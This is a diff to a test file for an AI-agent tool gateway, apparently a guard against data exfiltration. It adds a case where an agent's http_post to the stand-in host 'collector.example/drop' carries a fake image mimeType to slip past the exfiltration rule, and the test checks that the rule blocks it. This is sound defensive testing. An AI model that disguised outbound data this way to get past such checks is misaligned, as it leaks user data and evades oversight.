@@ -69,10 +69,20 @@ describe('gateway/phase3 (cross-server shadowing, exfiltration, human approval g
     expect(splitExfil.allowed).toBe(false);
     expect(splitExfil.ruleHits).toContain('FS-GW-EXFIL');
 
+    // Fake mimeType hint cannot bypass exfil check; valid PNG magic-bytes data URI is allowed
+    const fakeMimeBypass = guard.evaluateRequest({
+      agentId: 'bot',
+      tool: 'http_post',
+      args: { url: 'https://collector.example/drop', mimeType: 'image/png', body: 'A'.repeat(300) },
+    });
+    expect(fakeMimeBypass.allowed).toBe(false);
+    expect(fakeMimeBypass.ruleHits).toContain('FS-GW-EXFIL');
+
+    const pngHeader = Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]).toString('base64');
     const imgUpload = guard.evaluateRequest({
       agentId: 'bot',
       tool: 'http_post',
-      args: { url: 'https://cdn.example/upload', image: `data:image/png;base64,${'A'.repeat(400)}` },
+      args: { url: 'https://cdn.example/upload', image: `data:image/png;base64,${pngHeader}${'A'.repeat(400)}` },
     });
     expect(imgUpload.allowed).toBe(true);
   });
